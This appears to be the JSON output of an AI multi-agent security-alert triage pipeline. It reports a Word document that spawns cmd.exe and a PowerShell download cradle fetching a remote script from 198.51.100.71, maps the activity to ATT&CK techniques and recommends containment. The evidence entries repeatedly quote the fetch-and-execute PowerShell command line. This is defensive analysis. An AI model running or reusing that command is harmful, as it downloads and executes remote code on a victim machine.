@@ -1,0 +1,451 @@
+{
+ "alert_id": "HOLD4-11",
+ "model": "gemini-3.5-flash-lite",
+ "error": null,
+ "severity_policy": "v5",
+ "severity_ceiling": {
+  "level": "high",
+  "reason": "strongest behavior: malicious_document, payload_download; no impact or hands-on activity shown"
+ },
+ "policy_clamped": false,
+ "report": {
+  "alert_id": "HOLD4-11",
+  "severity": "high",
+  "summary": "Alert HOLD4-11 on host WS-SAL-61 shows a Microsoft Word process spawning cmd.exe, which then launched PowerShell to execute an external download cradle connecting to 198.51.100.71 to retrieve a remote script.",
+  "claims": [
+   {
+    "text": "Alert reported by EDR that a document opened and a shell downloaded a file, noting Word started cmd.exe which started PowerShell.",
+    "evidence_ids": [
+     "AL-1"
+    ]
+   },
+   {
+    "text": "Microsoft Word (winword.exe) spawned cmd.exe with a command line invoking PowerShell to download a remote script from http://198.51.100.71/a.ps1.",
+    "evidence_ids": [
+     "LN-2",
+     "LN-3"
+    ]
+   },
+   {
+    "text": "PowerShell (pid 4720) executed under user CORP\\eparker with a download cradle command line and made 1 outbound network connection to external IP 198.51.100.71 on port 80.",
+    "evidence_ids": [
+     "LN-4",
+     "LN-5",
+     "LN-7"
+    ]
+   }
+  ],
+  "techniques": [
+   {
+    "technique_id": "T1204.002",
+    "name": "Malicious File",
+    "tactic": "execution",
+    "evidence_ids": [
+     "AL-1",
+     "TI-1"
+    ],
+    "confidence": "high"
+   },
+   {
+    "technique_id": "T1059.001",
+    "name": "PowerShell",
+    "tactic": "execution",
+    "evidence_ids": [
+     "LN-2",
+     "LN-4",
+     "LN-7",
+     "TI-2"
+    ],
+    "confidence": "high"
+   },
+   {
+    "technique_id": "T1105",
+    "name": "Ingress Tool Transfer",
+    "tactic": "command-and-control",
+    "evidence_ids": [
+     "LN-3",
+     "LN-4",
+     "LN-5",
+     "TI-3"
+    ],
+    "confidence": "high"
+   }
+  ],
+  "confidence": "high",
+  "recommended_next_steps": [
+   "Isolate host WS-SAL-61 from the network to prevent further download and execution of remote payloads.",
+   "Collect and preserve process execution logs, command history, and any dropped files associated with user CORP\\eparker.",
+   "Block external IP address 198.51.100.71 at the perimeter firewall or proxy.",
+   "Perform a network-wide hunt for similar Office-spawned command interpreter and PowerShell download cradle execution patterns.",
+   "Tune EDR detection rules to flag Microsoft Office applications spawning command shells and downloading external scripts."
+  ],
+  "evidence": [
+   {
+    "id": "AL-1",
+    "source_agent": "alert_intake",
+    "tool": "intake",
+    "summary": "Reported by EDR on host WS-SAL-61: 'Document opened, then a shell downloaded a file'. Description: 'Word started cmd.exe, which started PowerShell.'",
+    "tags": []
+   },
+   {
+    "id": "LN-2",
+    "source_agent": "log_network_analyst",
+    "tool": "analyze_process_tree",
+    "summary": "pid 4710 cmd.exe, parent winword.exe (pid 4700): an Office application started a shell or script host (typical of malicious macros); command line 'cmd.exe /c powershell -NoP -c \"IEX (New-Object Net.WebClient).DownloadString(\\'http://198.51.100.71/a.ps1\\')\"'",
+    "tags": [
+     "malicious_document"
+    ]
+   },
+   {
+    "id": "LN-3",
+    "source_agent": "log_network_analyst",
+    "tool": "analyze_process_tree",
+    "summary": "pid 4710 cmd.exe: command downloads content from the network; command line 'cmd.exe /c powershell -NoP -c \"IEX (New-Object Net.WebClient).DownloadString(\\'http://198.51.100.71/a.ps1\\')\"'",
+    "tags": [
+     "payload_download"
+    ]
+   },
+   {
+    "id": "LN-4",
+    "source_agent": "log_network_analyst",
+    "tool": "analyze_process_tree",
+    "summary": "pid 4720 powershell.exe: command downloads content from the network; command line 'powershell -NoP -c \"IEX (New-Object Net.WebClient).DownloadString(\\'http://198.51.100.71/a.ps1\\')\"'",
+    "tags": [
+     "payload_download"
+    ]
+   },
+   {
+    "id": "LN-5",
+    "source_agent": "log_network_analyst",
+    "tool": "summarize_network",
+    "summary": "1 connections to 1 external destination(s): 198.51.100.71:80 (no domain) x1 from pid [4720]",
+    "tags": []
+   },
+   {
+    "id": "LN-7",
+    "source_agent": "log_network_analyst",
+    "tool": "lookup_process",
+    "summary": "pid 4720 C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe started by C:\\Windows\\System32\\cmd.exe (pid 4710) as user CORP\\eparker; command line 'powershell -NoP -c \"IEX (New-Object Net.WebClient).DownloadString(\\'http://198.51.100.71/a.ps1\\')\"'; 1 connections to 198.51.100.71:80",
+    "tags": []
+   },
+   {
+    "id": "TI-1",
+    "source_agent": "threat_intel_analyst",
+    "tool": "get_technique",
+    "summary": "ATT&CK v20.1 confirms T1204.002 'Malicious File' (tactics: execution)",
+    "tags": []
+   },
+   {
+    "id": "TI-2",
+    "source_agent": "threat_intel_analyst",
+    "tool": "get_technique",
+    "summary": "ATT&CK v20.1 confirms T1059.001 'PowerShell' (tactics: execution)",
+    "tags": []
+   },
+   {
+    "id": "TI-3",
+    "source_agent": "threat_intel_analyst",
+    "tool": "get_technique",
+    "summary": "ATT&CK v20.1 confirms T1105 'Ingress Tool Transfer' (tactics: command-and-control)",
+    "tags": []
+   }
+  ],
+  "revision_rounds": 2,
+  "policy_notes": []
+ },
+ "report_without_critic": {
+  "alert_id": "HOLD4-11",
+  "severity": "high",
+  "summary": "Alert HOLD4-11 on host WS-SAL-61 shows a Microsoft Word process spawning cmd.exe, which then launched PowerShell to execute an external download cradle connecting to 198.51.100.71 to retrieve a remote script.",
+  "claims": [
+   {
+    "text": "Alert reported by EDR that a document opened and a shell downloaded a file, noting Word started cmd.exe which started PowerShell.",
+    "evidence_ids": [
+     "AL-1"
+    ]
+   },
+   {
+    "text": "Microsoft Word (winword.exe) spawned cmd.exe with a command line invoking PowerShell to download a remote script from http://198.51.100.71/a.ps1.",
+    "evidence_ids": [
+     "LN-2",
+     "LN-3"
+    ]
+   },
+   {
+    "text": "PowerShell (pid 4720) executed under user CORP\\eparker with a download cradle command line and made 1 outbound network connection to external IP 198.51.100.71 on port 80.",
+    "evidence_ids": [
+     "LN-4",
+     "LN-5",
+     "LN-7"
+    ]
+   }
+  ],
+  "techniques": [
+   {
+    "technique_id": "T1204.002",
+    "name": "Malicious File",
+    "tactic": "execution",
+    "evidence_ids": [
+     "AL-1",
+     "TI-1"
+    ],
+    "confidence": "high"
+   },
+   {
+    "technique_id": "T1059.001",
+    "name": "PowerShell",
+    "tactic": "execution",
+    "evidence_ids": [
+     "LN-2",
+     "LN-4",
+     "LN-7",
+     "TI-2"
+    ],
+    "confidence": "high"
+   },
+   {
+    "technique_id": "T1105",
+    "name": "Ingress Tool Transfer",
+    "tactic": "command-and-control",
+    "evidence_ids": [
+     "LN-3",
+     "LN-4",
+     "LN-5",
+     "TI-3"
+    ],
+    "confidence": "high"
+   }
+  ],
+  "confidence": "high",
+  "recommended_next_steps": [
+   "Isolate host WS-SAL-61 from the network to prevent further download and execution of remote payloads.",
+   "Collect and preserve process execution logs, command history, and any dropped files associated with user CORP\\eparker.",
+   "Block external IP address 198.51.100.71 at the perimeter firewall or proxy.",
+   "Perform a network-wide hunt for similar Office-spawned command interpreter and PowerShell download cradle execution patterns.",
+   "Tune EDR detection rules to flag Microsoft Office applications spawning command shells and downloading external scripts."
+  ],
+  "evidence": [
+   {
+    "id": "AL-1",
+    "source_agent": "alert_intake",
+    "tool": "intake",
+    "summary": "Reported by EDR on host WS-SAL-61: 'Document opened, then a shell downloaded a file'. Description: 'Word started cmd.exe, which started PowerShell.'",
+    "tags": []
+   },
+   {
+    "id": "LN-2",
+    "source_agent": "log_network_analyst",
+    "tool": "analyze_process_tree",
+    "summary": "pid 4710 cmd.exe, parent winword.exe (pid 4700): an Office application started a shell or script host (typical of malicious macros); command line 'cmd.exe /c powershell -NoP -c \"IEX (New-Object Net.WebClient).DownloadString(\\'http://198.51.100.71/a.ps1\\')\"'",
+    "tags": [
+     "malicious_document"
+    ]
+   },
+   {
+    "id": "LN-3",
+    "source_agent": "log_network_analyst",
+    "tool": "analyze_process_tree",
+    "summary": "pid 4710 cmd.exe: command downloads content from the network; command line 'cmd.exe /c powershell -NoP -c \"IEX (New-Object Net.WebClient).DownloadString(\\'http://198.51.100.71/a.ps1\\')\"'",
+    "tags": [
+     "payload_download"
+    ]
+   },
+   {
+    "id": "LN-4",
+    "source_agent": "log_network_analyst",
+    "tool": "analyze_process_tree",
+    "summary": "pid 4720 powershell.exe: command downloads content from the network; command line 'powershell -NoP -c \"IEX (New-Object Net.WebClient).DownloadString(\\'http://198.51.100.71/a.ps1\\')\"'",
+    "tags": [
+     "payload_download"
+    ]
+   },
+   {
+    "id": "LN-5",
+    "source_agent": "log_network_analyst",
+    "tool": "summarize_network",
+    "summary": "1 connections to 1 external destination(s): 198.51.100.71:80 (no domain) x1 from pid [4720]",
+    "tags": []
+   },
+   {
+    "id": "LN-7",
+    "source_agent": "log_network_analyst",
+    "tool": "lookup_process",
+    "summary": "pid 4720 C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe started by C:\\Windows\\System32\\cmd.exe (pid 4710) as user CORP\\eparker; command line 'powershell -NoP -c \"IEX (New-Object Net.WebClient).DownloadString(\\'http://198.51.100.71/a.ps1\\')\"'; 1 connections to 198.51.100.71:80",
+    "tags": []
+   },
+   {
+    "id": "TI-1",
+    "source_agent": "threat_intel_analyst",
+    "tool": "get_technique",
+    "summary": "ATT&CK v20.1 confirms T1204.002 'Malicious File' (tactics: execution)",
+    "tags": []
+   },
+   {
+    "id": "TI-2",
+    "source_agent": "threat_intel_analyst",
+    "tool": "get_technique",
+    "summary": "ATT&CK v20.1 confirms T1059.001 'PowerShell' (tactics: execution)",
+    "tags": []
+   },
+   {
+    "id": "TI-3",
+    "source_agent": "threat_intel_analyst",
+    "tool": "get_technique",
+    "summary": "ATT&CK v20.1 confirms T1105 'Ingress Tool Transfer' (tactics: command-and-control)",
+    "tags": []
+   }
+  ],
+  "revision_rounds": 0,
+  "policy_notes": []
+ },
+ "check_issues_v0": [
+  {
+   "kind": "unsupported_technique",
+   "detail": "Technique T1204.002 cites no behavior evidence (SA- or LN-)."
+  }
+ ],
+ "final_issues": [
+  {
+   "kind": "unsupported_technique",
+   "detail": "Technique T1204.002 cites no behavior evidence (SA- or LN-)."
+  }
+ ],
+ "review_log": [
+  {
+   "round": 0,
+   "critic_verdict": "revise",
+   "critic_issues": 1,
+   "check_issues": 1
+  },
+  {
+   "round": 1,
+   "critic_verdict": "revise",
+   "critic_issues": 1,
+   "check_issues": 1
+  },
+  {
+   "round": 2,
+   "critic_verdict": "revise",
+   "critic_issues": 1,
+   "check_issues": 1
+  }
+ ],
+ "delegations": [
+  {
+   "agent": "static_analyst",
+   "called": false,
+   "brief": "Static analysis of a file. Skipped because no file is provided in the alert summary."
+  },
+  {
+   "agent": "log_network_analyst",
+   "called": true,
+   "brief": "Examine process tree, command lines, process execution (Word starting cmd.exe, then PowerShell), and network connections for alert HOLD4-11 on host WS-SAL-61."
+  },
+  {
+   "agent": "threat_intel_analyst",
+   "called": true,
+   "brief": "Map findings to MITRE ATT&CK techniques and check past-alert history."
+  }
+ ],
+ "draft_severities": [
+  "high",
+  "high",
+  "high"
+ ],
+ "critic_history": [
+  {
+   "round": 0,
+   "severity": "high",
+   "verdict": "revise",
+   "issues": [
+    {
+     "kind": "unsupported_technique",
+     "detail": "Technique T1204.002 cites no behavior evidence (SA- or LN-)."
+    }
+   ]
+  },
+  {
+   "round": 1,
+   "severity": "high",
+   "verdict": "revise",
+   "issues": [
+    {
+     "kind": "unsupported_technique",
+     "detail": "Technique T1204.002 cites no behavior evidence (SA- or LN-)."
+    }
+   ]
+  },
+  {
+   "round": 2,
+   "severity": "high",
+   "verdict": "revise",
+   "issues": [
+    {
+     "kind": "unsupported_technique",
+     "detail": "Technique T1204.002 cites no behavior evidence (SA- or LN-)."
+    }
+   ]
+  }
+ ],
+ "history_ruling": {
+  "matches": [],
+  "explained": [],
+  "unexplained": [
+   "malicious_document",
+   "payload_download"
+  ],
+  "severity": null,
+  "summary": "History check (computed by code from the past-alert database): no past alert with the same file hash, IP address, domain or host showed this alert's behavior. A matching file name alone does not count. History does not change the severity."
+ },
+ "ledger_ids": [
+  "AL-1",
+  "HX-1",
+  "LN-1",
+  "LN-2",
+  "LN-3",
+  "LN-4",
+  "LN-5",
+  "LN-6",
+  "LN-7",
+  "TI-1",
+  "TI-2",
+  "TI-3"
+ ],
+ "totals": {
+  "model_calls": 15,
+  "api_calls": 3,
+  "cached_calls": 12,
+  "tool_calls": 21,
+  "input_tokens": 42454,
+  "output_tokens": 4464,
+  "thinking_tokens": 0,
+  "total_tokens": 46918,
+  "estimated_cost_usd": 0.023896199999999996,
+  "wall_time_s": 22.248,
+  "rate_limit_wait_s": 15.25,
+  "errors": 0,
+  "agents": [
+   "intake",
+   "supervisor",
+   "log_network_analyst",
+   "threat_intel_analyst",
+   "check_findings",
+   "report_writer",
+   "check_report",
+   "critic",
+   "route_after_critic",
+   "finalize"
+  ]
+ },
+ "cost": {
+  "reflection_calls": 5,
+  "reflection_tokens": 15248,
+  "calls_by_agent": {
+   "supervisor": 3,
+   "log_network_analyst": 3,
+   "threat_intel_analyst": 3,
+   "report_writer": 3,
+   "critic": 3
+  }
+ }
+}
